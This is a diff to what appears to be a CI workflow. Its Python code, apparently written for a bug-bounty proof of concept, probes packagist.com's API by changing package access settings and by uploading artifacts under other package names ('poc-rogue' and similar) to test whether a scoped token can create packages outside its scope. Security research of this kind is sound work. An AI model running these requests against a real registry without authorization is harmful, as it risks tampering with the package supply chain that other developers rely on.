@@ -94,6 +94,20 @@ jobs:
           print("scope DELETE paket konfigurasi:", s, red(b)[:200])
           s, b = call("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-pub/", "PUT", {"defaultSubrepositoryAccess": "no-access"})
           print("scope PUT paket konfigurasi:", s, red(b)[:200])
+          for other in ("bb-bugbounty-packagist-poc/poc-other", "bb-bugbounty-packagist-poc/poc-rogue", "bb-research-a/poc-rogue2"):
+              zb = io.BytesIO()
+              with zipfile.ZipFile(zb, "w") as z:
+                  z.writestr("composer.json", json.dumps({"name": other, "version": "1.0." + str(int(time.time()) % 1000), "type": "library"}))
+              s, b = call("https://packagist.com/api/packages/artifacts/", "POST", raw=zb.getvalue(), extra={"X-FILENAME": "scope-other.zip"})
+              oid = None
+              try:
+                  oid = json.loads(b).get("id")
+              except Exception:
+                  pass
+              print("scope unggah artefak nama LAIN %s:" % other, s, red(b)[:160])
+              if oid:
+                  s, b = call("https://packagist.com/api/packages/", "POST", {"repoType": "artifact", "artifactIds": [oid]})
+                  print("scope buat paket dari artefak nama LAIN %s:" % other, s, red(b)[:160])
           s, b = call("https://packagist.com/api/packages/", "POST", {"repoType": "artifact", "artifactIds": [aid or 0]}) if aid else (0, "skip")
           print("scope POST /api/packages/ (buat paket baru):", s, red(b)[:200])
           s, b = call("https://packagist.com/api/suborganizations/", "GET")
